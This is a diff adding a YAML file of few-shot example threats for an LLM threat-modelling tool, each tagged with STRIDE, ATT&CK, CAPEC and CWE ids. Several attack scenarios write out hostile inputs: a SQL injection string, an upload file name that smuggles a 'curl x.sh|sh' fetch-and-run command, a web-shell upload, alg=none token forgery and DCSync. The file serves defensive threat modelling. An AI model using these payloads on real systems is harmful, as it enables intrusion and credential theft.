@@ -1,0 +1,130 @@
+# Reference threats shown to the LLM before it analyses a component (few-shot examples).
+#
+# Why: in every 2025-2026 study that measured it, examples were the cheapest lever on
+# LLM threat quality. TRIAGE drops from MAP 0.59 to 0.27 without in-context examples
+# (Høst, Lison & Moonen, https://arxiv.org/abs/2508.18439); few-shot raises STRIDE
+# accuracy from 63 % to 71 % (AbdulGhaffar & Matrawy, https://arxiv.org/abs/2505.04101)
+# and lets general models match a cyber-specialised one (Pourhanifeh et al.,
+# https://arxiv.org/abs/2605.10808).
+#
+# Keys are asset types from asset_types_community.yaml (after normalisation), plus
+# "actor" and "default". Each value is a list of threats in the output schema of the
+# stride_analysis prompt, trimmed to the fields that show style and depth. The prompt
+# tells the model they illustrate the expected level of detail and must not be copied.
+#
+# Rules for adding an example:
+# - Every attack_id must be a real ATT&CK technique whose tactic fits the category
+#   (MitreMapping._coherent_techniques drops the others).
+# - Every capec_id must be in the local CAPEC corpus (tests/test_threat_examples.py).
+# - Name the root cause and the asset; never write a generic checklist item.
+
+examples:
+  database:
+    - category: Tampering
+      title: "SQL injection through the order search filter rewrites rows in Orders DB"
+      description: "The search endpoint concatenates the 'status' filter into a SQL string. The application account has UPDATE rights on the orders table, so an injected statement changes order amounts."
+      attack_scenario: "1. Attacker sends status=shipped';UPDATE orders SET total=0-- to the public search API.\n2. The app tier runs the concatenated query with its service account.\n3. Order totals are rewritten before invoicing."
+      prerequisites: ["network access to the public API"]
+      attack_ids: ["T1190"]
+      capec_ids: []
+      cwe_ids: ["89"]
+
+  web-server:
+    - category: Elevation of Privilege
+      title: "Web shell uploaded through the unrestricted avatar upload on Portal Web"
+      description: "The upload handler checks the Content-Type header only and stores files under the web root, so a .jsp file is executed by the server with its service account."
+      attack_scenario: "1. Attacker registers a free account.\n2. Uploads shell.jsp with Content-Type image/png.\n3. Requests /uploads/shell.jsp and runs commands as the web server account."
+      prerequisites: ["self-service account"]
+      attack_ids: ["T1190", "T1505.003"]
+      capec_ids: ["CAPEC-650"]
+      cwe_ids: ["434"]
+
+  api-gateway:
+    - category: Elevation of Privilege
+      title: "Broken object level authorization on GET /orders/{id} behind Public API"
+      description: "The gateway validates the token but forwards the order ID unchanged, and the order service never checks that the order belongs to the caller (OWASP API1:2023)."
+      attack_scenario: "1. Attacker logs in with their own account.\n2. Iterates /orders/{id} over sequential IDs.\n3. Reads other customers' orders and addresses."
+      prerequisites: ["valid low-privilege token"]
+      attack_ids: ["T1190"]
+      capec_ids: ["CAPEC-1"]
+      cwe_ids: ["639"]
+
+  auth-server:
+    - category: Spoofing
+      title: "ID token signature not verified by Login Service clients (alg=none)"
+      description: "Relying parties accept the 'alg' header from the token, so an unsigned token with an arbitrary 'sub' claim is accepted as a valid login."
+      attack_scenario: "1. Attacker captures any ID token.\n2. Rewrites the header to alg=none and the subject to an administrator.\n3. Presents it to a relying party and gets an admin session."
+      prerequisites: ["one valid token as a template"]
+      attack_ids: ["T1606"]
+      capec_ids: ["CAPEC-196"]
+      cwe_ids: ["347"]
+
+  domain-controller:
+    - category: Information Disclosure
+      title: "DCSync of the krbtgt hash from Directory by an over-privileged service account"
+      description: "A backup service account holds 'Replicating Directory Changes All'. Whoever controls it can request password data over DRSUAPI like a domain controller would."
+      attack_scenario: "1. Attacker compromises the backup server that stores the service account password.\n2. Runs a DCSync request against the domain controller.\n3. Obtains the krbtgt and administrator hashes."
+      prerequisites: ["credentials of an account with replication rights", "network access to the DC on RPC"]
+      attack_ids: ["T1003.006"]
+      capec_ids: []
+      cwe_ids: ["269"]
+
+  message-broker:
+    - category: Tampering
+      title: "Forged payment events published on Event Bus by any internal client"
+      description: "The broker accepts publishes on the payments topic from any authenticated client and consumers trust the event body, so one compromised service can mark unpaid orders as paid."
+      attack_scenario: "1. Attacker gains code execution on the inventory service.\n2. Publishes payment.completed events for chosen order IDs.\n3. Shipping releases goods for unpaid orders."
+      prerequisites: ["foothold on any service holding broker credentials"]
+      attack_ids: ["T1565.002"]
+      capec_ids: []
+      cwe_ids: ["345"]
+
+  workstation:
+    - category: Elevation of Privilege
+      title: "Macro-laden invoice opened on Finance Workstation runs a loader"
+      description: "Office macros are allowed for documents from the internet and mail reaches the workstation directly, so a spearphishing attachment executes with the user's rights."
+      attack_scenario: "1. Attacker sends an invoice-themed .docm to a finance user.\n2. The user enables content.\n3. The macro starts a loader that beacons out and harvests browser credentials."
+      prerequisites: ["user email address"]
+      attack_ids: ["T1566.001", "T1204.002"]
+      capec_ids: ["CAPEC-163"]
+      cwe_ids: []
+
+  cicd:
+    - category: Tampering
+      title: "Malicious pipeline step injected through a pull request on Build Server"
+      description: "Pipelines run the repository's own build file for pull requests from forks, with deployment credentials in the environment."
+      attack_scenario: "1. Attacker opens a pull request that edits the build file.\n2. The pipeline runs it with production deploy secrets.\n3. A backdoored artifact is published and deployed."
+      prerequisites: ["ability to open a pull request"]
+      attack_ids: ["T1195.002"]
+      capec_ids: ["CAPEC-439"]
+      cwe_ids: ["829"]
+
+  faas:
+    - category: Elevation of Privilege
+      title: "Event injection in Resize Function turns an S3 object key into a shell command"
+      description: "The function passes the uploaded object key to a shell call, so a crafted key runs commands with the function's IAM role."
+      attack_scenario: "1. Attacker uploads a file named 'a;curl x.sh|sh;.png'.\n2. The storage event triggers the function.\n3. The command runs and reads the role's temporary credentials."
+      prerequisites: ["upload access to the bucket"]
+      attack_ids: ["T1648", "T1059"]
+      capec_ids: ["CAPEC-248"]
+      cwe_ids: ["78"]
+
+  actor:
+    - category: Spoofing
+      title: "MFA fatigue against Operator after password spraying"
+      description: "The operator's password is in a breach corpus and push notifications are approved with one tap, so repeated push requests eventually get accepted."
+      attack_scenario: "1. Attacker sprays the breached password on the VPN portal.\n2. Sends repeated push requests at night.\n3. The operator approves one and the attacker gets a session."
+      prerequisites: ["operator username", "a password from a breach"]
+      attack_ids: ["T1110.003", "T1621"]
+      capec_ids: ["CAPEC-600"]
+      cwe_ids: ["308"]
+
+  default:
+    - category: Information Disclosure
+      title: "Plaintext database credentials in Billing App configuration readable by any local user"
+      description: "The service reads its database password from a world-readable properties file, so any foothold on the host yields database access."
+      attack_scenario: "1. Attacker gets a low-privilege shell through another flaw.\n2. Reads /opt/billing/app.properties.\n3. Connects to the database with the service account."
+      prerequisites: ["local access to the host"]
+      attack_ids: ["T1552.001"]
+      capec_ids: []
+      cwe_ids: ["256"]
